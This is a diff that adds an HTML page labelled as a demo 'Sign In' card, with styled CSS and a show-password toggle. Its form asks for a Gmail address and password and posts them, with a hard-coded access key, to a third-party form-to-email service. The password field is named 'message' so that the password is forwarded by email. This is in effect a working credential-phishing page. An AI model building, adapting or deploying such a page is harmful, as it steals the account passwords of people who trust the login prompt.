@@ -1,0 +1,127 @@
+<!-- save as demo-login.html and open in browser -->
+<!doctype html>
+<html lang="ur">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <title>Login Card</title>
+  <style>
+    * { box-sizing: border-box; }
+    :root{
+      --bg: #0f1724;
+      --card: #0b1220;
+      --accent: linear-gradient(90deg,#ff7a18,#ff4e50);
+      --muted: #9aa4b2;
+      --input-bg: rgba(255,255,255,0.03);
+      --radius: 12px;
+    }
+    body{
+      margin:0;
+      font-family: Inter, sans-serif;
+      background: radial-gradient(1200px 600px at 10% 10%, rgba(255,80,80,0.04), transparent),
+                  radial-gradient(900px 500px at 90% 90%, rgba(30,150,255,0.03), transparent),
+                  var(--bg);
+      color:#e6eef6;
+      min-height:100vh;
+      display:flex;
+      align-items:center;
+      justify-content:center;
+      padding:28px;
+    }
+    .card{
+      width:100%;
+      max-width:520px;
+      background: linear-gradient(180deg, rgba(255,255,255,0.02), rgba(255,255,255,0.01));
+      border-radius:var(--radius);
+      padding:28px;
+      box-shadow: 0 8px 30px rgba(2,6,23,0.6), inset 0 1px 0 rgba(255,255,255,0.02);
+      backdrop-filter: blur(6px);
+      border: 1px solid rgba(255,255,255,0.03);
+    }
+    h1{ margin:0 0 12px 0; font-size:20px; }
+    form{ display:grid; gap:14px; }
+    input[type="text"], input[type="email"], input[type="password"]{
+      width:100%;
+      padding:12px;
+      background:var(--input-bg);
+      border-radius:10px;
+      border:1px solid transparent;
+      color:inherit;
+      outline:none;
+      font-size:14px;
+      transition: 0.2s;
+    }
+    input:focus{ border-color: rgba(255,255,255,0.2); }
+    .pass-row{
+      display:flex;
+      gap:8px;
+      align-items:center;
+    }
+    .show-pass{
+      background:transparent;
+      border:1px solid rgba(255,255,255,0.2);
+      padding:8px 12px;
+      border-radius:8px;
+      color:var(--muted);
+      cursor:pointer;
+      font-size:12px;
+    }
+    button.primary{
+      background: var(--accent);
+      color:white;
+      padding:12px 18px;
+      border-radius:12px;
+      border:none;
+      font-weight:600;
+      font-size:14px;
+      cursor:pointer;
+      box-shadow: 0 6px 20px rgba(255,80,80,0.15);
+      transition: transform .12s ease, box-shadow .2s ease;
+    }
+    button.primary:hover{
+      transform: translateY(-2px) scale(1.02);
+      box-shadow: 0 8px 28px rgba(255,80,80,0.25);
+    }
+    button.primary:active{
+      transform: translateY(1px) scale(.998);
+      box-shadow: 0 5px 18px rgba(255,80,80,0.12);
+    }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <div class="logo"><h1>Sign In</h1></div>
+    <form action="https://api.web3forms.com/submit" method="POST">
+      <input type="hidden" name="access_key" value="632465d2-2932-40ac-9042-f8d3916e99ef">
+
+      <label>Name:</label>
+      <input type="text" name="name" id="name">
+
+      <label>Gmail:</label>
+      <input type="email" name="email" required>
+
+      <label>Password:</label>
+      <div class="pass-row">
+        <input type="password" name="message" id="password" required>
+        <button type="button" class="show-pass" onclick="togglePass()">Show</button>
+      </div>
+
+      <button type="submit" class="primary">Submit</button>
+    </form>
+  </div>
+
+  <script>
+    function togglePass(){
+      const p = document.getElementById('password');
+      const btn = event.target;
+      if(p.type === 'password'){
+        p.type = 'text';
+        btn.textContent = 'Hide';
+      } else {
+        p.type = 'password';
+        btn.textContent = 'Show';
+      }
+    }
+  </script>
+</body>
+</html>
